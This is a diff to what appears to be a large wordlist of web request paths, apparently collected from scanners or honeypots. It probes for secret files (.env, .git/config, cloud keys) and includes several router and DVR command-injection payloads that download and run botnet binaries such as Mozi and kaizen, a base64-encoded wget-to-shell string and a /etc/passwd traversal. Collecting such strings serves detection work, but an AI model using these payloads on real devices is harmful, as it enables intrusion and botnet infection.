@@ -419,13 +419,13 @@ static../.git/config
 swagger.json
 terraform.tfvars
 .well-known/pki-validation/update
+GponForm/diag_Form_images/
 assets../.git/config
 config/aws.json
 media../.git/config
 .env.2
 .s3cfg
 .ssh/authorized_keys
-GponForm/diag_Form_images/
 api/.env.local
 backup/.git/config
 composer.lock
@@ -510,6 +510,7 @@ src/.env.local
 v2/_catalog
 weblogin.cgi
 xmlrpc.php
+..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
 .dockerenv
 .env.bak_
 .env.old_
@@ -543,7 +544,6 @@ credentials.yml
 django/settings.py
 php_info.php
 vpn/js/rdx/core/lang/rdx_en.json.gz
-..%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd
 .env.prev
 .env.prod.local
 .env.saved
@@ -1188,6 +1188,7 @@ gcloud-credentials.json
 gcp-key.json
 git/.env
 gitlab-ci.yml
+goform/setUsbUnload
 html/index.html
 identity
 identity/jsLibs/IdmBrandingBar.js
@@ -1513,7 +1514,7 @@ gcp/.env
 gemini.env
 global-protect/prelogin.esp
 globalprotect/login.esp
-goform/setUsbUnload
+goform/formWsc
 graphql/.env
 grems-frontend/.env
 hasura/.env
@@ -2020,7 +2021,6 @@ gitlab-ci/.env
 gitlab/.env
 global.asa
 go.mod
-goform/formWsc
 google-ai.json
 google/service-account.json
 havoc/
@@ -4372,10 +4372,12 @@ cgi-bin/luci/_stok=/api/xqsystem/init_info
 cgi-bin/luci/_stok=/locale_form=country
 cgi-bin/luci/api/xqsystem/init_info
 cgi-bin/luci/web
+cgi-bin/mainfunction.cgi
 cgi-bin/mainfunction.cgi/cvmcfgupload_1=2
 cgi-bin/mt/mt-xmlrpc.cgi
 cgi-bin/nagios3/status.cgi
 cgi-bin/nagios4/status.cgi
+cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=ZWNobyBETElOS09LO3dnZXQgLXFPLSBodHRwOi8vMTgxLjE1LjI0NC4xODYvY3NzL2ZvbnRzL2kuc2h8c2h8fC9iaW4vYnVzeWJveCB3Z2V0IC1xTy0gaHR0cDovLzE4MS4xNS4yNDQuMTg2L2Nzcy9mb250cy9pLnNofHNoO2VjaG8gRExJTktPSw%3D%3D
 cgi-bin/popen.cgi_command=%60cd_%7BIFS%7D%2Ftmp%3Brm_%7BIFS%7D-rf_%7BIFS%7Dwget.sh%3Bwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bbusybox_%7BIFS%7Dwget_%7BIFS%7Dhttp:%2F%2F64.188.91.188%2Fwget.sh%3Bsh_%7BIFS%7Dwget.sh_%7BIFS%7Dhytec%3B%60_v=0.1303033443137912
 cgi-bin/printenv
 cgi-bin/printenv.pl
@@ -4849,6 +4851,7 @@ development/config.env
 development/sendgrid.env
 device.rsp_opt=sys_cmd=___S_O_S_T_R_E_A_MAX____cd+%2Ftmp%3Bwget+-qO-+http%3A%2F%2F37.16.74.169%2FSakura.sh%7Csh%3Bwget+-qO-+http%3A%2F%2F37.16.74.169%2FSakura.sh%7Csh%3Bbusybox+wget+-qO-+http%3A%2F%2F37.16.74.169%2FSakura.sh%7Csh_
 df2communitywebsite/.env
+diag.html_images/
 dialer/.env
 digitalscience/.env
 dist/.env.local
@@ -6376,6 +6379,7 @@ shared/.env.jpg
 shared/sendgrid.env
 shell__cd__IFS_/tmp_rm__IFS_-rf__IFS_wget.sh_wget__IFS_http://127.0.0.1/wget.sh_busybox__IFS_wget__IFS_http://127.0.0.1/wget.sh_sh__IFS_wget.sh__IFS_mvpower__
 shell_cmd=cd+/tmp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp%3Bwget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k%3Bchmod+777+.k%3B./.k+selfrep.mvp
+shell_cmd=cd+/tmp_wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh__/bin/busybox+wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh_sh+/tmp/.i__/bin/busybox+sh+/tmp/.i
 shibboleth/.env
 ship/.env
 shipping/.env
@@ -8353,8 +8357,6 @@ cfn-template.json
 cgi-bin/ExportSettings.sh
 cgi-bin/ViewLog.asp
 cgi-bin/c
-cgi-bin/mainfunction.cgi
-cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=ZWNobyBETElOS09LO3dnZXQgLXFPLSBodHRwOi8vMTgxLjE1LjI0NC4xODYvY3NzL2ZvbnRzL2kuc2h8c2h8fC9iaW4vYnVzeWJveCB3Z2V0IC1xTy0gaHR0cDovLzE4MS4xNS4yNDQuMTg2L2Nzcy9mb250cy9pLnNofHNoO2VjaG8gRExJTktPSw%3D%3D
 cgi-bin/nas_sharing.cgi_user=messagebus_passwd=_cmd=15_system=aWQ=
 cgi-bin/network_tools
 cgi-bin/userLogin
@@ -8626,7 +8628,6 @@ development/.env_v=18e62111ad3564f8
 developmentserver/metadatauploader_CONTENTTYPE=MODEL_CLIENT=1
 device.rsp_opt=___S_O_S_T_R_E_A_MAX____mdb=sos_mdc=wget+http%3A%2F%2F94.26.106.220%2Fbullshi
 device.rsp_opt=sys_cmd=___S_O_S_T_R_E_A_MAX____mdb=sos_mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.89%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20dvr
-diag.html_images/
 disclaimer.php/.env
 dist.tar.gz
 dist/js
@@ -9524,7 +9525,6 @@ shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:45884/Mozi.a_chmod+777+Mozi.a_
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:51758/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
 shell_cd+/tmp_rm_DEFANGED+__wget+http://127.0.0.1:55843/Mozi.a_chmod+777+Mozi.a_/tmp/Mozi.a+jaws
 shell_cd+/tmp_wget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k__chmod+777+.k__./.k+selfrep.jaws__exit_wget+-q+http://127.0.0.1/a3f8d2/kaizen.mpsl+-O+.k__chmod+777+.k__./.k+selfrep.jaws__exit_wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm7+-O+.k__chmod+777+.k__./.k+selfrep.jaws__exit_wget+-q+http://127.0.0.1/a3f8d2/kaizen.arm+-O+.k__chmod+777+.k__./.k+selfrep.jaws
-shell_cmd=cd+/tmp_wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh__/bin/busybox+wget+-O+/tmp/.i+http://127.0.0.1/css/fonts/i.sh_sh+/tmp/.i__/bin/busybox+sh+/tmp/.i
 site-backup.zip_v=18e6211c4ee12c48
 site.zip_v=18e6211c5dadc151
 site/.env_v=18e6211266a83631
